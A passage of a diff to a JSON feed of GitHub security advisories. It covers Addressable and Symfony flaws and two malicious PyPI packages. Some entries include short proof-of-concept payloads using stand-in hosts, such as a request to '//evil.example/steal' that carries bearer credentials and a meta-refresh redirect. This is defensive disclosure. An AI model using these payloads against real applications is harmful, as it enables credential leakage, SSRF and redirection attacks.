@@ -1,12 +1,291 @@
 {
   "feed": "github-advisories",
   "source": "https://api.github.com/advisories?type=reviewed&per_page=100&sort=published&direction=desc",
-  "fetched_at": "2026-12-01T19:28:31+00:00",
+  "fetched_at": "2026-12-02T00:13:27+00:00",
   "window_days": 3,
-  "window_start": "2026-11-29",
-  "window_end": "2026-12-01",
-  "count": 81,
+  "window_start": "2026-11-30",
+  "window_end": "2026-12-02",
+  "count": 100,
   "items": [
+    {
+      "cve": "CVE-2026-141536",
+      "ghsa": "GHSA-qg8x-qm93-fw27",
+      "title": "Addressable URI#request_uri returns control characters unencoded with possible HTTP request splitting",
+      "description": "### Impact\n\n`Addressable::URI#request_uri` returns the path and query as stored, including carriage returns, line feeds, other control characters and spaces. `#request_uri` was designed to be written into an HTTP request line, so a client that does that with a URI built from untrusted input could have the request line ended early and extra headers, or a second request, added after it. The HTTP protocol interprets text after the line break as headers, which can add or override headers such as `Host` or `Authorization`, or, with keep-alive, could potentially start a second request on the same connection. What that might achieve depends on the client and the server it talks to.\n\n`Addressable::URI.parse` and the `path=` and `query=` setters accept control characters, and `#request_uri` joins the path and query without encoding them. RFC 9112 §3 doesn't allow CR, LF or space in a request targ",
+      "severity": "low",
+      "published": "2026-12-01T23:55:58+00:00",
+      "link": "https://github.com/advisories/GHSA-qg8x-qm93-fw27"
+    },
+    {
+      "cve": "CVE-2026-141535",
+      "ghsa": "GHSA-c7j3-jq7p-v3pr",
+      "title": "Addressable URI#hostname strips brackets from hosts that aren't IP literals",
+      "description": "### Impact\n\n`Addressable::URI.parse` accepts a host in brackets even when the text inside isn't an IPv6 address or an IPvFuture literal, such as `http://[127.0.0.1]/` or `http://[localhost]/`. `#host` keeps the brackets, but `#hostname` strips them, so code that checks `host` and connects to `hostname` checks one name and connects to another. `Net::HTTP` connects to `hostname` when given an Addressable URI.\n\nRFC 3986 §3.2.2 allows brackets only around an IP-literal: an IPv6 address or an IPvFuture literal (`v1.…`). Ruby's `URI` and curl reject anything else. The bracketed form of a name or IPv4 address doesn't resolve: `IPAddr.new(\"[127.0.0.1]\")` raises and `Resolv.getaddresses(\"[127.0.0.1]\")` returns `[]`, while the stripped form resolves normally. A valid IPv6 literal such as `[::1]` isn't affected, because `IPAddr` accepts its bracketed form.\n\nAn application is affected if it:\n\n- pars",
+      "severity": "low",
+      "published": "2026-12-01T23:55:10+00:00",
+      "link": "https://github.com/advisories/GHSA-c7j3-jq7p-v3pr"
+    },
+    {
+      "cve": "CVE-2026-141537",
+      "ghsa": "GHSA-v6hg-69pc-4f3f",
+      "title": "Addressable URI normalization takes quadratic time on long runs of combining marks",
+      "description": "### Impact\n\nNormalizing a URI that contains a long run of combining marks takes time quadratic in the length of the run. A 16 kB path takes about 2 seconds of CPU time. The marks can also be pct-encoded, so a URI with only ASCII characters triggers it. An attacker who can submit a URI that an application normalizes, compares or matches against a template can hold a worker for seconds per request, and for over a minute with longer input. There is no confidentiality or integrity impact.\n\n`String#unicode_normalize` orders the combining marks after a character with a loop that is quadratic in their number, and Addressable calls it on attacker-controlled text. It is reached from:\n\n- `URI.normalize_component`, so `#normalize`, `#normalized_path` and the other `normalized_*` methods, `#==`, `#===`, `#display_uri`, `#route_from` and `#route_to`\n- `URI.normalized_encode`\n- `Template#expand`, `#ma",
+      "severity": "low",
+      "published": "2026-12-01T23:53:53+00:00",
+      "link": "https://github.com/advisories/GHSA-v6hg-69pc-4f3f"
+    },
+    {
+      "cve": "CVE-2026-141538",
+      "ghsa": "GHSA-qrq6-rcpx-pmm6",
+      "title": "Addressable URI userinfo setters store delimiters raw, so the serialized URI names a different host",
+      "description": "### Impact\n\n`Addressable::URI#user=`, `#password=`, `#userinfo=` and the matching `Addressable::URI.new` options store the value they are given without encoding or rejecting delimiters. A value containing `/`, `?` or `#` ends the userinfo early when the URI is serialized, so `#to_s` names a different host than `#host` and `#origin` report.\n\nThe URI object keeps the component as assigned, and its own accessors agree with each other: `host` is the host the application set, and `origin` is built from it. `#to_s` joins the components with their delimiters but doesn't encode them, so `user = \"alice@evil.example/\"` serializes as `https://alice@evil.example/@api.example.com/…`. Addressable and Ruby's `URI` both read `evil.example` as the host of that string. A `[` or `]` in the userinfo makes the serialized URI fail to parse, a `:` in the user moves the rest of it into the password, and browser",
+      "severity": "medium",
+      "published": "2026-12-01T23:52:47+00:00",
+      "link": "https://github.com/advisories/GHSA-qrq6-rcpx-pmm6"
+    },
+    {
+      "cve": "CVE-2026-141539",
+      "ghsa": "GHSA-mrrj-5mhw-rcf2",
+      "title": "Addressable native IDNA backend truncates a host at a pct-encoded NUL when normalizing",
+      "description": "### Impact\n\nWith the native IDNA backend, which Addressable uses when the `idn-ruby` gem is installed, a host with a pct-encoded NUL is cut short when it is normalized. `Addressable::URI#normalized_host` decodes the host and passes each label to libidn, which reads the NUL as the end of the string and drops the rest of the label. `http://internal.example%00x/` normalizes to `http://internal.example/`.\n\n`#host` and `#to_s` keep the host as written, while `#normalize`, `#normalized_host`, `#normalized_authority`, `#normalized_site`, `#origin` and `#display_uri` give the shortened host, and `#==` treats the URI as equal to one with the shortened host. An application that checks one form and uses the other can be made to send a request to a host it meant to block: a denylist check of `uri.host` lets `internal.example%00x` through, and a request built from `uri.normalize` or `uri.origin` goes",
+      "severity": "medium",
+      "published": "2026-12-01T23:50:07+00:00",
+      "link": "https://github.com/advisories/GHSA-mrrj-5mhw-rcf2"
+    },
+    {
+      "cve": "CVE-2026-141531",
+      "ghsa": "GHSA-x378-rg7m-2c49",
+      "title": "Addressable display_uri shows a deceptive label boundary for a host label that decodes to U+3002",
+      "description": "### Impact\n\nIDNA2003 requires U+3002 IDEOGRAPHIC FULL STOP, U+FF0E FULLWIDTH FULL STOP and U+FF61 HALFWIDTH IDEOGRAPHIC FULL STOP to be recognized as dots, and treats two domain names as the same whichever of these separators they use (Section 3.1 of RFC 3490). `Addressable::IDNA.to_unicode`, and so `Addressable::URI#display_uri`, decodes an A-label whose Unicode form contains U+3002, with both the pure-Ruby and the native IDNA implementations. `xn--victimexample-882l.attacker.example` is incorrectly displayed as `victim。example.attacker.example`. It should instead be rendered as itself.\n\nWith the native implementation, `Addressable::URI.parse(uri.display_uri.to_s).normalized_host` gives `victim.example.attacker.example`. An application that stores or passes on this `display_uri` output and later parses it again, or compares it with other domain names, gets a different host. A user readi",
+      "severity": "low",
+      "published": "2026-12-01T23:49:19+00:00",
+      "link": "https://github.com/advisories/GHSA-x378-rg7m-2c49"
+    },
+    {
+      "cve": "CVE-2026-141529",
+      "ghsa": "GHSA-h78h-gj97-g737",
+      "title": "Addressable::Template builds its regexp in quadratic time for patterns with non-ASCII characters or many adjacent expressions",
+      "description": "### Impact\n\n`Addressable::Template` builds a regular expression from its pattern the first time it's needed, by `#match`, `#extract`, `#to_regexp`, `#variables` (and its aliases `#keys` and `#names`), `#variable_defaults` or `#freeze`. When the pattern has non-ASCII characters, or a long run of expressions with no literal text between them (such as `{a}{b}{c}`), building it takes time quadratic in the pattern's length. A non-ASCII pattern of a few hundred kilobytes takes seconds on MRI and longer on JRuby. A run of 5,000 expressions, 15 KB, takes about 4 seconds on MRI and 8 seconds on JRuby. Other templates build in linear time.\n\nThe cost is in the pattern, not in the URI being matched, so only an application that builds templates from untrusted input is affected. Matching untrusted URIs against the application's own templates isn't. The regular expression is cached on the template, so ",
+      "severity": "low",
+      "published": "2026-12-01T23:48:42+00:00",
+      "link": "https://github.com/advisories/GHSA-h78h-gj97-g737"
+    },
+    {
+      "cve": "CVE-2026-141528",
+      "ghsa": "GHSA-xj9m-f88p-5j38",
+      "title": "Addressable: Regular Expression Denial of Service in templates with several variables",
+      "description": "### Impact\n\nWithin the URI template implementation in Addressable, some templates with several variables still generate regular expressions vulnerable to excessive backtracking. GHSA-9f42-57jx-vpp3 reported these templates and listed 2.9.1 as patched, but its fix didn't cover these shapes:\n\n1. An expression followed by text that can start with a comma: a literal comma or another expression (e.g., `{+a,b,c},{+d}` or `{+v1,v2,v3,v4,v5,v6,v7,v8}{c*}`, or, with exploded variables, `{c*,d*},{+a*}`). A run of commas can be divided between the expression's last variable and what follows it in O(n^2) ways, and the cost grows quickly with the number of variables, especially exploded ones.\n2. An expression that repeats a variable name (e.g., `{+a,c,c,c}`). Its regular expression is the one 2.9.0 generated, which is cubic in the input length for this example.\n3. Expressions next to each other with ",
+      "severity": "medium",
+      "published": "2026-12-01T23:47:52+00:00",
+      "link": "https://github.com/advisories/GHSA-xj9m-f88p-5j38"
+    },
+    {
+      "cve": "CVE-2026-141526",
+      "ghsa": "GHSA-xfg6-27c4-wr4r",
+      "title": "Addressable: Regular Expression Denial of Service in templates with exploded variables next to other variables",
+      "description": "### Impact\n\nWithin the URI template implementation in Addressable, some templates with exploded variables still generate regular expressions vulnerable to excessive backtracking. GHSA-4w5q-wg7v-w6gp reported expressions with several exploded variables and listed 2.9.1 as patched, but its fix didn't cover these shapes:\n\n1. An exploded expression directly before an expression with exploded variables (e.g., `{a*}{.a*,b*,c}`), which is cubic in the input length.\n2. Several exploded variables in a `.` or default expression (e.g., `{.a*,b*,c}`, which is quadratic, or `{c*,d*,a*}`, which is cubic).\n3. An unexploded variable between exploded ones in a `?` or `&` expression (e.g., `{?a*,b,c*}`), which is quadratic in the number of members.\n4. An exploded variable followed by unexploded ones in a `/`, `.` or default expression (e.g., `{a*,b,c}-`), which is quadratic.\n\nA run of members can be divid",
+      "severity": "medium",
+      "published": "2026-12-01T23:40:36+00:00",
+      "link": "https://github.com/advisories/GHSA-xfg6-27c4-wr4r"
+    },
+    {
+      "cve": "CVE-2026-141527",
+      "ghsa": "GHSA-grhv-8jgq-r74x",
+      "title": "Addressable: Regular Expression Denial of Service in templates with literal text between expressions",
+      "description": "### Impact\n\nWithin the URI template implementation in Addressable, templates with literal text between expressions generate regular expressions vulnerable to excessive backtracking when a variable before the literal text can also match it. Realistic templates are affected:\n\n- `/{year}-{month}-{day}`, where each variable can contain `-`\n- `/v{major}.{minor}.{patch}`, where each variable can contain `.`\n- `{+base}/{+path}/{+file}`, where each variable can contain `/`\n- `{+path}/{name}-{+rest}`, where `path` can contain `/` and `name` can contain `-`\n\nA run of the literal's characters can be divided among k variables in O(n^k) ways. When `Template#match` or `Template#extract` is called with a maliciously crafted URI, this can result in uncontrolled resource consumption, leading to denial of service. With 2.9.2, `/{year}-{month}-{day}` and `{+base}/{+path}/{+file}` each take about 10 seconds",
+      "severity": "medium",
+      "published": "2026-12-01T23:39:07+00:00",
+      "link": "https://github.com/advisories/GHSA-grhv-8jgq-r74x"
+    },
+    {
+      "cve": "CVE-2026-141525",
+      "ghsa": "GHSA-jrfq-gw62-2f3j",
+      "title": "Addressable: Regular Expression Denial of Service in Addressable templates on MRI Ruby 3.2 and TruffleRuby",
+      "description": "### Impact\n\nAddressable 2.9.1 changed the regular expressions generated for URI templates to fix GHSA-9f42-57jx-vpp3 and GHSA-4w5q-wg7v-w6gp. The new regular expressions contain lookaround assertions for some expressions, such as `{a}{b}`, `{a,b}`, `{/a,b}`, `{?a*,b}` and expressions with an exploded variable followed by unexploded ones. MRI Ruby 3.2 doesn't memoize a regular expression that contains a lookaround, and memoization is decided for the whole template's regular expression, so one such expression makes the rest of the template backtrack as on older Rubies. TruffleRuby 40.0 also backtracks for some of these regular expressions.\n\nAs a result, templates that 2.9.0 matched in linear time on these runtimes are polynomial since 2.9.1. On MRI Ruby 3.2, this includes templates that combine a common shape with one of those expressions, such as `/{year}-{month}-{day}/{a}{b}`. When `Temp",
+      "severity": "medium",
+      "published": "2026-12-01T23:38:16+00:00",
+      "link": "https://github.com/advisories/GHSA-jrfq-gw62-2f3j"
+    },
+    {
+      "cve": "CVE-2026-141524",
+      "ghsa": "GHSA-q5vw-6v74-fg2g",
+      "title": "Addressable::Template#match and #extract take variable names from the URI, so a URI can add or reassign variables",
+      "description": "### Impact\n\n`Addressable::Template#match` and `#extract` take the name of a variable in a `;`, `?` or `&` expression from the URI, not from the template, when the variable isn't exploded. The template `/search{?q}` matches `/search?admin=true` and gives `{\"q\" => nil, \"admin\" => \"true\"}`: the mapping has a variable the template doesn't have, and `q` is missing its value. The URI can also give its value to another of the template's variables, which takes the first value it's given. `/files{;version}/{id}` matches `/files;id=secret/42` and gives `id` the value `\"secret\"`, not the `42` in its place in the path.\n\nA URI Template can only expand such a variable to its own name followed by `=` (Sections 3.2.7 to 3.2.9 of RFC 6570), and matching assigns the parts of a URI \"to the named variables\" (Section 1.4). So these URIs aren't expansions of the template, and the mappings name variables that ",
+      "severity": "low",
+      "published": "2026-12-01T23:36:55+00:00",
+      "link": "https://github.com/advisories/GHSA-q5vw-6v74-fg2g"
+    },
+    {
+      "cve": "CVE-2026-141469",
+      "ghsa": "GHSA-7cfw-w2rf-f3jc",
+      "title": "fast-xml-parser: Quadratic-time (ReDoS-class) denial of service in XMLValidator attribute scanner, default options",
+      "description": "### Summary\n\nReported by Nikhil Agrawal, Mettle Labs; reproduced only against a clean local install of `fast-xml-parser@5.11.2` on their own machine. `scanAttributeTokens` in `src/validator.js` rescans a leading-whitespace run on every loop iteration when it hits a stray `=`, giving Theta(n^2) time. A few-hundred-KB input stalls the event loop for tens of seconds. Reachable on the default path via both `XMLValidator.validate(xml)` and `new XMLParser().parse(xml, true)`, no non-default options.\n\n### Details\n\n\n`src/validator.js`, `scanAttributeTokens` — on a `=` with no attribute name before it, `i` is reset to one past the **token start**, not past the `=`, so the leading-whitespace scan repeats:\n\n```js\nfunction scanAttributeTokens(attrStr) {\n  const tokens = [];\n  const len = attrStr.length;\n  let i = 0;\n  while (i < len) {\n    const tokenStart = i;\n    // Leading whitespace before the n",
+      "severity": "medium",
+      "published": "2026-12-01T23:35:22+00:00",
+      "link": "https://github.com/advisories/GHSA-7cfw-w2rf-f3jc"
+    },
+    {
+      "cve": null,
+      "ghsa": "GHSA-jwjq-c2gw-w78m",
+      "title": "Malicious code in executor-engine (PyPI)",
+      "description": "Part of the \"Hades\" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of executor-engine were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully\ncharacterized here. See the linked references for detailed analysis and indicators of compromise.",
+      "severity": "high",
+      "published": "2026-12-01T23:14:47+00:00",
+      "link": "https://github.com/advisories/GHSA-jwjq-c2gw-w78m"
+    },
+    {
+      "cve": null,
+      "ghsa": "GHSA-2cv2-jjxv-85fg",
+      "title": "Malicious code in funcdesc (PyPI)",
+      "description": "Part of the \"Hades\" wave of the Shai-Hulud supply-chain campaign. On 2026-06-08, malicious phantom releases of funcdesc were published to PyPI using stolen credentials. The package executes a bundled JavaScript payload (via the Bun runtime) on import that harvests and exfiltrates credentials and attempts self-propagation. This entry is a summary; behavior may not be fully characterized here. See the linked references for detailed analysis and indicators of compromise.",
+      "severity": "high",
+      "published": "2026-12-01T23:10:06+00:00",
+      "link": "https://github.com/advisories/GHSA-2cv2-jjxv-85fg"
+    },
+    {
+      "cve": "CVE-2026-123824",
+      "ghsa": "GHSA-5jff-8h8q-r5qx",
+      "title": "Symfony: XXE (Local File Read) in Config XmlUtils::parse() via validateOnParse = true",
+      "description": "### Description\n\n`Symfony\\Component\\Config\\Util\\XmlUtils::parse()` sets `$dom->validateOnParse = true` immediately before calling `loadXML()`, and only rejects documents carrying a doctype afterwards. Enabling DTD validation makes libxml load and process the doctype during `loadXML()`, which includes resolving external entities. `LIBXML_NONET` blocks `http://` but not `file://`, so a `file://` entity is read from disk before the doctype rejection can run.\n\nThis is the same defect as CVE-2026-45071 (GHSA-x6g4-fwcc-jj8w), which removed the flag from `Crawler::addXmlContent()` in the DomCrawler component. The occurrence in the Config component was not addressed at the time.\n\nThe clearest evidence is what libxml reports when the referenced file is not well formed on its own, since the errors are attributed to that file:\n\n```\n[ERROR 77] Premature end of data in tag root line 2 (in file:///...",
+      "severity": "low",
+      "published": "2026-12-01T23:04:16+00:00",
+      "link": "https://github.com/advisories/GHSA-5jff-8h8q-r5qx"
+    },
+    {
+      "cve": "CVE-2026-123746",
+      "ghsa": "GHSA-8f57-m8wj-x65w",
+      "title": "Symfony: Programmatic Logins Skip the checkPostAuth() Method of User Checkers",
+      "description": "### Description\n\n`Security::login()` and `UserAuthenticatorInterface::authenticateUser()` log a user in programmatically, for example after a password reset or after an email verification link. The fix for CVE-2024-50341 made `Security::login()` call the `checkPreAuth()` method of the user checker of the firewall. But neither method ran `checkPostAuth()`: this method runs on the `security.authentication.success` event, which `AuthenticatorManager::authenticateUser()` did not dispatch.\n\nAs a consequence, an account that a user checker rejects in `checkPostAuth()`, such as an expired account, was refused by form login and the other authenticators of the firewall, but could still be logged in through these methods.\n\nApplications are affected when they use a custom user checker that rejects users in `checkPostAuth()` and log users in programmatically. On 6.4 and up, the default user checker ",
+      "severity": "low",
+      "published": "2026-12-01T21:45:52+00:00",
+      "link": "https://github.com/advisories/GHSA-8f57-m8wj-x65w"
+    },
+    {
+      "cve": "CVE-2026-141530",
+      "ghsa": "GHSA-fccw-gx6q-mh6c",
+      "title": "Addressable pure IDNA implementation skips the nameprep bidi rule, so hosts under different domains can display identically",
+      "description": "### Impact\n\nNameprep, part of IDNA2003, requires a label with a right-to-left character to have no left-to-right characters, and to start and end with a right-to-left character (Section 6 of RFC 3491 and Section 6 of RFC 3454). Without the rule, two strings with the same characters in a different order can display identically. `Addressable::IDNA.to_unicode` in the pure-Ruby IDNA implementation, and so `Addressable::URI#display_uri`, doesn't apply the rule, so it decodes labels that break it. The native implementation, which uses libidn, applies the rule and isn't affected.\n\nWhen a label is next to a right-to-left label, the bidirectional algorithm can display its digits or letters on the other side of the dot between them. A label that breaks the rule lets an attacker choose which side they end up on, so a host under a domain the attacker controls can display identically to a host under ",
+      "severity": "low",
+      "published": "2026-12-01T21:44:23+00:00",
+      "link": "https://github.com/advisories/GHSA-fccw-gx6q-mh6c"
+    },
+    {
+      "cve": "CVE-2026-121949",
+      "ghsa": "GHSA-q8jq-xrf4-v5j8",
+      "title": "Symfony: HtmlSanitizer Does Not URL-Sanitize srcset and imagesrcset Leading to Media Scheme and Host Allow-List Bypass",
+      "description": "### Description\n\n`W3CReference::ATTRIBUTES` marks `srcset` and `imagesrcset` as allowed attributes, but `UrlAttributeSanitizer::getSupportedAttributes()` does not list them, so no URL sanitizer is registered for either. The DOM visitor preserves an attribute value verbatim when no sanitizer handles it, so attacker-controlled responsive-image URL lists survive unchanged and the media scheme and host allow-lists are bypassed. The fixes for CVE-2026-45753 and CVE-2026-48761 extended the same attribute list but did not cover these two attributes.\n\nThe same policy correctly drops the equivalent `img[src]` value, so this is not a configuration mistake but a missing sanitizer for two browser-active URL attributes.\n\n```php\n$config = (new HtmlSanitizerConfig())->allowSafeElements()\n    ->allowMediaSchemes(['https'])->allowMediaHosts(['trusted.example']);\n$sanitizer = new HtmlSanitizer($config);\n\n",
+      "severity": "low",
+      "published": "2026-12-01T21:33:51+00:00",
+      "link": "https://github.com/advisories/GHSA-q8jq-xrf4-v5j8"
+    },
+    {
+      "cve": "CVE-2026-118517",
+      "ghsa": "GHSA-c76g-9c4c-gxrw",
+      "title": "Symfony: HtmlSanitizer allowLinkHosts() / allowMediaHosts() Bypass via URLs Without a Well-Formed Authority: Incomplete Fix for CVE-2026-45066",
+      "description": "### Description\n\n`UrlSanitizer` parses URLs with `league/uri`, which follows RFC 3986. For a special scheme written with no authority slashes, such as `http:evil.example`, RFC 3986 yields scheme `http`, host `null` and path `evil.example`. The sanitizer then skips the host allow-list check because the host is null, and with `allowRelativeLinks(true)` it also waives the rejection of hostless URLs, so the URL is kept. Browsers parse the same string per the WHATWG URL standard. There, `//` is optional when the scheme differs from the scheme of the page. The authority is then `evil.example`, and navigation goes to `http://evil.example/`. With the scheme of the page, as `https:evil.example` on an https page, browsers read a relative path instead. So on an https site, the attacker uses `http:`.\n\nThe guard added for CVE-2026-45066 rejects the one-slash and three-slash spellings but not the zero",
+      "severity": "low",
+      "published": "2026-12-01T21:31:08+00:00",
+      "link": "https://github.com/advisories/GHSA-c76g-9c4c-gxrw"
+    },
+    {
+      "cve": "CVE-2026-121373",
+      "ghsa": "GHSA-wm2w-4mgj-vw33",
+      "title": "Symfony: HtmlSanitizer MetaRefreshAttributeSanitizer Matches Only a Narrow Subset of the Browser Refresh Grammar: Incomplete Fix for CVE-2026-48761",
+      "description": "### Description\n\nThe `MetaRefreshAttributeSanitizer` introduced for CVE-2026-48761 sanitizes the refresh URL only when the `content` attribute matches:\n\n```php\n/^(\\s*\\d+\\s*[;,]\\s*url\\s*=\\s*)([\"\\']?)(.+?)\\2(\\s*)$/i\n```\n\nThe browser grammar, the WHATWG shared declarative refresh steps, is broader: the separator after the time may be ASCII whitespace alone, with no `;` or `,`, and the `url=` keyword is optional. Directives the browser honours but the regex misses are **returned unchanged**, so the attacker URL skips `UrlSanitizer` entirely and both `allowLinkSchemes` and `allowLinkHosts` are defeated for the refresh navigation.\n\n```php\n$c = (new HtmlSanitizerConfig())->allowStaticElements()->allowLinkHosts(['trusted.example']);\n$s = new HtmlSanitizer($c);\n\n$s->sanitizeFor('head', '<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/\">');\n// <meta http-equiv=\"refresh\" />, correct\n",
+      "severity": "medium",
+      "published": "2026-12-01T21:30:04+00:00",
+      "link": "https://github.com/advisories/GHSA-wm2w-4mgj-vw33"
+    },
+    {
+      "cve": "CVE-2026-118513",
+      "ghsa": "GHSA-5w3m-mfwg-9f8r",
+      "title": "Symfony: X509Authenticator and X509AuthenticationListener Read Escaped RFC 2253 Commas and Bare Slashes Inside a DN Value as RDN Boundaries",
+      "description": "### Description\n\n`X509Authenticator` extracts the user identifier from the Subject DN (Distinguished Name) that the web server passes in `$_SERVER['SSL_CLIENT_S_DN']`. The fix for CVE-2026-45063 anchored that extraction to an RDN (Relative Distinguished Name) boundary:\n\n```php\n'#(?:^|[,/])\\s*(?:emailAddress|1\\.2\\.840\\.113549\\.1\\.9\\.1)=([^,/@]++@[^,/]++)#'\n```\n\n`(?:^|[,/])` is not escape-aware. The expression runs against an already serialized DN, so it cannot tell an RDN separator from a separator character that occurs inside a value. Both serializations a web server can emit are affected, in opposite directions.\n\nUnder RFC 2253, used by Apache and by nginx's `$ssl_client_s_dn`, a comma inside a value is escaped as `\\,`, and the expression reads it as a separator regardless. A certificate whose single `CN` is `jdoe,emailAddress=admin@example.com`, issued to a holder whose genuine address",
+      "severity": "high",
+      "published": "2026-12-01T21:28:47+00:00",
+      "link": "https://github.com/advisories/GHSA-5w3m-mfwg-9f8r"
+    },
+    {
+      "cve": "CVE-2026-123125",
+      "ghsa": "GHSA-4qpf-57w4-m3wc",
+      "title": "Symfony: Ip Constraint public/private Modes Accept IPv4-Mapped and IPv4-Compatible IPv6 Addresses: SSRF Filter Bypass",
+      "description": "### Description\n\n`Symfony\\Component\\Validator\\Constraints\\IpValidator` decides the public, private and reserved classification for the `Ip` constraint's filtered modes solely from PHP's `FILTER_FLAG_NO_PRIV_RANGE` and `FILTER_FLAG_NO_RES_RANGE` flags, with no second check.\n\nThose flags are an incomplete basis for this purpose, in two ways.\n\n**Whole ranges are covered by neither flag.** `100.64.0.0/10` (RFC 6598 shared address space, which is genuinely routed internal space), the TEST-NET ranges `192.0.2.0/24`, `198.51.100.0/24`, `203.0.113.0/24`, and `198.18.0.0/15` (RFC 2544 benchmarking) are accepted by every mode, as is the entire IPv6 special-purpose family: 6to4 (`2002::/16`), Teredo (`2001::/32`), NAT64 (`64:ff9b::/96`, `64:ff9b:1::/48`), documentation (`2001:db8::/32`) and benchmarking (`2001:0002::/48`).\n\n**Classification is also spelling dependent for IPv6.** `::7f00:1` is accep",
+      "severity": "medium",
+      "published": "2026-12-01T21:26:51+00:00",
+      "link": "https://github.com/advisories/GHSA-4qpf-57w4-m3wc"
+    },
+    {
+      "cve": "CVE-2026-121971",
+      "ghsa": "GHSA-gq53-v8w2-gjhj",
+      "title": "Symfony: ScopingHttpClient Sends the Credentials of Its Default Scope to Other Origins Through Network-Path References",
+      "description": "### Description\n\n`ScopingHttpClient` applies the options of a scope, such as `auth_bearer`, `auth_basic`, `headers` or `local_cert`, to the URLs that match that scope only. A relative URL is resolved against the `base_uri` of the default scope, and the options of that scope were merged before the URL was resolved. A network-path reference such as `//evil.example/steal` carries its own host: it resolves to a URL outside of the base URI's origin, which no scope matches, yet it kept the merged options, so the request was sent to that host with the credentials of the default scope. The absolute spelling of the same URL, `https://evil.example/steal`, gets none of them.\n\n```php\n$client = ScopingHttpClient::forBaseUri(HttpClient::create(), 'https://api.example.com/', [\n    'auth_bearer' => 'secret',\n]);\n\n$client->request('GET', '//evil.example/steal'); // sent to evil.example with \"Authorizatio",
+      "severity": "high",
+      "published": "2026-12-01T21:25:28+00:00",
+      "link": "https://github.com/advisories/GHSA-gq53-v8w2-gjhj"
+    },
+    {
+      "cve": "CVE-2026-122053",
+      "ghsa": "GHSA-hqp2-7rr8-hf26",
+      "title": "Symfony: ObjectNormalizer Dotted-Key Property-Path Traversal Bypasses #[Ignore] on Nested Objects",
+      "description": "### Description\n\n`ObjectNormalizer::isAllowedAttribute()` treats any attribute name containing `.` (and, from 6.4, `[`) as writable, and `setAttributeValue()` hands the name straight to `PropertyAccessor::setValue()`, which parses it as a property path and traverses into the nested object.\n\nA payload key such as `customer.admin` therefore writes to `$order->customer->admin`, bypassing the `#[Ignore]` metadata of the nested class. That metadata is only consulted when the nested object is denormalized in its own right, never when it is reached through a path. `#[Groups]` restrictions are not bypassed: the path is only accepted when no groups are passed in the context, and then groups restrict nothing.\n\nNo allowlist stands in the way. When the root class carries no `#[Ignore]` and no `#[Groups]`, `AbstractNormalizer::getAllowedAttributes()` returns `false` and every key in the payload is le",
+      "severity": "medium",
+      "published": "2026-12-01T21:24:11+00:00",
+      "link": "https://github.com/advisories/GHSA-hqp2-7rr8-hf26"
+    },
+    {
+      "cve": "CVE-2026-123339",
+      "ghsa": "GHSA-wg5q-m2ww-f3c9",
+      "title": "Symfony: Inline Fragments Let Untrusted Forwarded Headers Set the Host, Scheme and Port of the URLs Generated for the Main Request",
+      "description": "### Description\n\nWhen a page renders an inline fragment, with `render()` in Twig or with an ESI tag rendered inline because no gateway cache is used, `SubRequestHandler` adds `127.0.0.1` to the trusted proxies while the sub-request runs, with the trusted header set of the application, so that the internal sub-request is trusted. `RouterListener::onKernelFinishRequest()` runs inside that window: when the sub-request finishes, it rebuilds the router's `RequestContext` from the main request with `RequestContext::fromRequest()`. If the main request itself came from `127.0.0.1`, its `X-Forwarded-*` and `Forwarded` headers are then trusted, although the application never declared `127.0.0.1` a trusted proxy.\n\nFrom that point on, every absolute URL the router generates for the rest of the main request takes its host, scheme and port from headers sent by the client: `url()` in Twig, `UrlGenerato",
+      "severity": "low",
+      "published": "2026-12-01T21:22:18+00:00",
+      "link": "https://github.com/advisories/GHSA-wg5q-m2ww-f3c9"
+    },
+    {
+      "cve": "CVE-2026-123119",
+      "ghsa": "GHSA-c7hm-wqwp-f9v8",
+      "title": "Symfony: NoPrivateNetworkHttpClient Does Not Pin the Checked IP of Cached Hosts, Letting DNS Rebinding Enumerate Internal Ports: Incomplete Fix for CVE-2024-50342",
+      "description": "### Description\n\n`NoPrivateNetworkHttpClient` resolves the host of each request and checks the IP before connecting. To make the decorated client connect to that same IP, it passes the IP with the `resolve` option. It also caches the IP of each host. But it passed the IP with `resolve` only when it resolved a host for the first time. On the next requests to the same host, the decorated client resolved the host again by itself.\n\nAn attacker who controls the DNS of a host can use DNS rebinding. The first lookup then returns a public IP and the next ones a private IP. When an application sends several requests to that host through the same client, the later requests connect to the private IP. This happens for example when an application fetches several URLs of a repository provided by a user. The check of the `primary_ip` in the `on_progress` callback still aborts the request before anythin",
+      "severity": "low",
+      "published": "2026-12-01T21:21:00+00:00",
+      "link": "https://github.com/advisories/GHSA-c7hm-wqwp-f9v8"
+    },
+    {
+      "cve": "CVE-2026-58250",
+      "ghsa": "GHSA-3g5q-cfh2-cq67",
+      "title": "NATS Server: Denial of service via repeated pre-authentication leafnode INFO messages",
+      "description": "### Background\n\nNATS.io is a high performance open source pub-sub distributed communication technology, built for the cloud, on-premise, IoT and edge computing.\n\nThe NATS Server supports leafnode connections between servers.\n\n### Problem Description\n\nAn unauthenticated peer with network access to a leafnode listener with compression enabled could crash the server during the pre-authentication leafnode handshake.\n\nThe issue occurs after repeated leafnode `INFO` protocol messages before a leafnode connection had completed authentication and account setup. Certain state expected later in the handshake could be nil and then later dereferenced, causing a process panic.\n\n### Affected Versions\n\nVersions v2.12.7, v2.11.16 and below are vulnerable. The issue is fixed in v2.12.8 and v2.11.17.\n\n### Workarounds\n\nDisabling leafnode compression can mitigate the issue until fixed versions are deployed.",
+      "severity": "high",
+      "published": "2026-12-01T21:20:07+00:00",
+      "link": "https://github.com/advisories/GHSA-3g5q-cfh2-cq67"
+    },
+    {
+      "cve": "CVE-2026-118515",
+      "ghsa": "GHSA-h38r-xrmh-cwhr",
+      "title": "Symfony: The Serializer Builds UploadedFile Objects From Request Data, Letting a Client Point an Upload at Any Server File",
